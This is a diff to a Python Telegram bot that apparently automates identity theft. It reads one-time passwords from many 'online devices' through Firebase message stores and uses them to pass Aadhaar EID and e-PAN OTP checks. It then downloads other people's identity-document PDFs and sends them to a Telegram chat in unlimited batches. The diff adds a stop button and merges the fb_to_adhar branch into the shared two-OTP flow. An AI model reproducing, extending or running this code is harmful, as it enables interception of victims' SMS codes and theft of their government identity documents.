@@ -581,6 +581,9 @@ def get_adhar_to_pan_menu_keyboard():
 def get_cancel_keyboard():
     return {'inline_keyboard': [[{'text': '✗  Cancel', 'callback_data': 'cancel_action'}]]}
 
+def get_stop_batch_keyboard():
+    return {'inline_keyboard': [[{'text': '🛑 Stop Batch', 'callback_data': 'cancel_action'}]]}
+
 # ============== UI MENUS & FORMATTING ==============
 def show_start_menu(chat_id, first_name):
     u = get_user(chat_id)
@@ -718,7 +721,7 @@ def show_about_bot(chat_id):
         f"Your platform for PAN profile verification & available-device batch lookups.</blockquote>\n\n"
         f"<b>❖ 𝐅𝐞𝐚𝐭𝐮𝐫𝐞𝐬 & 𝐒𝐞𝐚𝐫𝐜𝐡 𝐌𝐨𝐝𝐞𝐬</b>\n"
         f"◈ <b>PAN Search</b> — Find PAN profile details via mobile authentication.\n"
-        f"◈ <b>Adhar to PAN & Firebase Batches</b> — Processes available online devices (up to <code>{MAX_BATCH_DEVICES}</code>/batch, <code>{OTP_TIMEOUT}s</code> OTP timeout).\n\n"
+        f"◈ <b>Adhar to PAN & Firebase Batches</b> — Unlimited batches (up to <code>{MAX_BATCH_DEVICES}</code>/batch, <code>{OTP_TIMEOUT}s</code> OTP timeout).\n\n"
         f"<b>❖ 𝐒𝐮𝐩𝐩𝐨𝐫𝐭 & 𝐀𝐝𝐦𝐢𝐧</b>\n"
         f"<blockquote>👑 <b>Admin:</b> {OWNER_USERNAME}\n"
         f"📢 <b>Channel:</b> {CHANNEL_LINK}</blockquote>\n"
@@ -1737,13 +1740,6 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
     """
     Runs unlimited batches of up to MAX_BATCH_DEVICES (10) devices per batch.
     Never skips batches with fewer than 10 devices and renders a 2-column table.
-    For fb_to_adhar:
-      1. Request OTP #1 (Retrieve EID) using that phone.
-      2. Wait 30s for OTP #1 in that same device's Firebase messages.
-      3. Submit OTP #1 -> get EID (12-digit identifier).
-      4. Request OTP #2 (download) using the EID.
-      5. Wait 30s for OTP #2 in that same device.
-      6. Submit OTP #2 -> download PDF -> send to Telegram.
     """
     async def _runner():
         processed_cids = set()
@@ -1775,7 +1771,7 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
             batch_total_planned = batch_start_idx + len(batch_devices) - 1
             done_in_batch = 0
 
-            async def _refresh_board():
+            async def _refresh_board(reply_markup=None):
                 async with board_lock:
                     cur_done = total_devices_processed + done_in_batch
                     edit_message(
@@ -1789,12 +1785,16 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
                             fail_total,
                             all_pairs,
                         ),
+                        reply_markup=reply_markup or get_stop_batch_keyboard(),
                     )
 
             await _refresh_board()
 
             async def _handle_one_device(pos: int, dev: dict):
                 nonlocal total_pdfs_sent, ok_total, fail_total, done_in_batch
+                if get_session(chat_id).get("step") != "running_firebase_batch":
+                    return
+
                 global_idx = batch_start_idx + pos - 1
                 cid = dev["cid"]
                 phones = dev["phones"]
@@ -1802,123 +1802,6 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
                 suffix_id = phones[0][-4:] if phones else cid[-4:]
                 tag = dev.get("tag") or f"@{cid[:8].upper()}"
                 col_left = f"[{global_idx:02d}] …{suffix_id} ({tag})"
-
-                if mode == "fb_to_adhar":
-                    if not phones:
-                        async with board_lock:
-                            fail_total += 1
-                            all_pairs.append((col_left, "❌ No phone found"))
-                            done_in_batch += 1
-                        await _refresh_board()
-                        return
-
-                    phone_10 = phones[0]
-                    seen_otps = set()
-                    known_keys = set(dev.get("known_keys") or set())
-                    sess = None
-
-                    try:
-                        # 1. Request OTP #1 (Retrieve EID) using that phone
-                        req1_ok, req1_res = await asyncio.to_thread(request_otp1_retrieve_eid_sync, phone_10)
-                        if not req1_ok:
-                            async with board_lock:
-                                fail_total += 1
-                                all_pairs.append((col_left, f"❌ {req1_res}"))
-                                done_in_batch += 1
-                            await _refresh_board()
-                            return
-
-                        sess = req1_res["session"]
-                        txn1 = req1_res["txn_no"]
-
-                        # 2. Wait 30s for OTP #1 in that same device's Firebase messages
-                        otp1 = await wait_for_device_otp_30s(
-                            dev["firebase_url"],
-                            cid,
-                            known_keys=known_keys,
-                            seen_otps=seen_otps,
-                            timeout_sec=OTP_TIMEOUT,
-                        )
-                        if not otp1:
-                            async with board_lock:
-                                fail_total += 1
-                                all_pairs.append((col_left, "❌ EID OTP timeout (No SMS arrived)"))
-                                done_in_batch += 1
-                            await _refresh_board()
-                            return
-
-                        seen_otps.add(otp1)
-
-                        # 3. Submit OTP #1 -> get EID (no need to find it in messages)
-                        eid_ok, eid_res = await asyncio.to_thread(submit_otp1_get_eid_sync, sess, phone_10, txn1, otp1)
-                        if not eid_ok:
-                            async with board_lock:
-                                fail_total += 1
-                                all_pairs.append((col_left, f"❌ {eid_res}"))
-                                done_in_batch += 1
-                            await _refresh_board()
-                            return
-
-                        eid_digits = eid_res["eid"]
-
-                        # 4. Request OTP #2 (download) using the EID
-                        req2_ok, req2_res = await asyncio.to_thread(request_otp2_for_eid_sync, sess, eid_digits)
-                        if not req2_ok:
-                            async with board_lock:
-                                fail_total += 1
-                                all_pairs.append((col_left, f"❌ {req2_res}"))
-                                done_in_batch += 1
-                            await _refresh_board()
-                            return
-
-                        txn2 = req2_res
-
-                        # 5. Wait 30s for OTP #2 in that same device
-                        otp2 = await wait_for_device_otp_30s(
-                            dev["firebase_url"],
-                            cid,
-                            known_keys=known_keys,
-                            seen_otps=seen_otps,
-                            timeout_sec=OTP_TIMEOUT,
-                        )
-                        if not otp2:
-                            async with board_lock:
-                                fail_total += 1
-                                all_pairs.append((col_left, "❌ Download OTP timeout (No SMS arrived)"))
-                                done_in_batch += 1
-                            await _refresh_board()
-                            return
-
-                        seen_otps.add(otp2)
-
-                        # 6. Submit OTP #2 -> download PDF -> send to Telegram
-                        dl_ok, dl_res = await asyncio.to_thread(submit_otp2_download_pdf_sync, sess, eid_digits, txn2, otp2)
-                        if not dl_ok:
-                            async with board_lock:
-                                fail_total += 1
-                                all_pairs.append((col_left, f"❌ {dl_res}"))
-                                done_in_batch += 1
-                            await _refresh_board()
-                            return
-
-                        fname = dl_res["filename"]
-                        pdf_bytes = dl_res["pdf_bytes"]
-                        holder = dl_res.get("name") or eid_res.get("name") or fname
-                        send_document(
-                            chat_id,
-                            pdf_bytes,
-                            filename=fname,
-                            caption=f"📄 <b>{html.escape(fname)}</b> (Batch #{batch_num}, Device: <code>{html.escape(cid[:12])}</code>)",
-                        )
-                        total_pdfs_sent += 1
-                        async with board_lock:
-                            ok_total += 1
-                            all_pairs.append((col_left, f"🟢 Done ({holder})"))
-                            done_in_batch += 1
-                        await _refresh_board()
-                    finally:
-                        _close_epan_session(sess)
-                    return
 
                 if mode == "fb_to_pan_details":
                     otp_val = await wait_for_device_otp_30s(
@@ -1941,7 +1824,13 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
                     await _refresh_board()
                     return
 
-                # fb_to_pan_pdfs and fb_to_adhar_pan_pdfs
+                # Two-OTP flow for fb_to_adhar, fb_to_pan_pdfs, and fb_to_adhar_pan_pdfs:
+                # 1. Request OTP #1 (Retrieve EID) using phone
+                # 2. Wait 30s for OTP #1 in that same device's Firebase messages
+                # 3. Submit OTP #1 -> get EID (12-digit identifier)
+                # 4. Request OTP #2 (download) using EID
+                # 5. Wait 30s for OTP #2 in that same device
+                # 6. Submit OTP #2 -> download PDF -> send to Telegram
                 if not phones:
                     async with board_lock:
                         fail_total += 1
@@ -1954,6 +1843,7 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
                 seen_otps = set()
                 known_keys = set(dev.get("known_keys") or set())
                 sess = None
+
                 try:
                     req1_ok, req1_res = await asyncio.to_thread(request_otp1_retrieve_eid_sync, phone_10)
                     if not req1_ok:
@@ -1966,8 +1856,13 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
 
                     sess = req1_res["session"]
                     txn1 = req1_res["txn_no"]
+
                     otp1 = await wait_for_device_otp_30s(
-                        dev["firebase_url"], cid, known_keys=known_keys, seen_otps=seen_otps, timeout_sec=OTP_TIMEOUT
+                        dev["firebase_url"],
+                        cid,
+                        known_keys=known_keys,
+                        seen_otps=seen_otps,
+                        timeout_sec=OTP_TIMEOUT,
                     )
                     if not otp1:
                         async with board_lock:
@@ -1978,6 +1873,7 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
                         return
 
                     seen_otps.add(otp1)
+
                     eid_ok, eid_res = await asyncio.to_thread(submit_otp1_get_eid_sync, sess, phone_10, txn1, otp1)
                     if not eid_ok:
                         async with board_lock:
@@ -1988,6 +1884,7 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
                         return
 
                     eid_digits = eid_res["eid"]
+
                     req2_ok, txn2 = await asyncio.to_thread(request_otp2_for_eid_sync, sess, eid_digits)
                     if not req2_ok:
                         async with board_lock:
@@ -1998,7 +1895,11 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
                         return
 
                     otp2 = await wait_for_device_otp_30s(
-                        dev["firebase_url"], cid, known_keys=known_keys, seen_otps=seen_otps, timeout_sec=OTP_TIMEOUT
+                        dev["firebase_url"],
+                        cid,
+                        known_keys=known_keys,
+                        seen_otps=seen_otps,
+                        timeout_sec=OTP_TIMEOUT,
                     )
                     if not otp2:
                         async with board_lock:
@@ -2009,6 +1910,7 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
                         return
 
                     seen_otps.add(otp2)
+
                     dl_ok, dl_res = await asyncio.to_thread(submit_otp2_download_pdf_sync, sess, eid_digits, txn2, otp2)
                     if not dl_ok:
                         async with board_lock:
@@ -2367,6 +2269,7 @@ def handle_message(chat_id, msg):
         status_msg = send_message(
             chat_id,
             f"⚡ <b>FIREBASE AUTO BATCH DOWNLOAD</b>\n\n<i>Scanning available online devices (max {MAX_BATCH_DEVICES}/batch, {OTP_TIMEOUT}s OTP timeout)...</i>",
+            reply_markup=get_stop_batch_keyboard(),
         )
         status_mid = status_msg.get('result', {}).get('message_id') if status_msg else None
         set_session(chat_id, 'running_firebase_batch', {'mode': mode, 'fb_urls': fb_urls})
@@ -2535,7 +2438,7 @@ def handle_callback_query(cq):
             except Exception: pass
         _close_epan_session(s.get('data', {}).get('epan_sess'))
         clear_session(chat_id)
-        edit_message(chat_id, message_id, f"<b>{BOT_NAME}</b>\n{DIVIDER}\n<i>✗ Action cancelled.</i>")
+        edit_message(chat_id, message_id, f"<b>{BOT_NAME}</b>\n{DIVIDER}\n<i>✗ Action / Batch stopped.</i>", reply_markup=get_main_keyboard(chat_id))
         return
 
     if data == 'check_join':
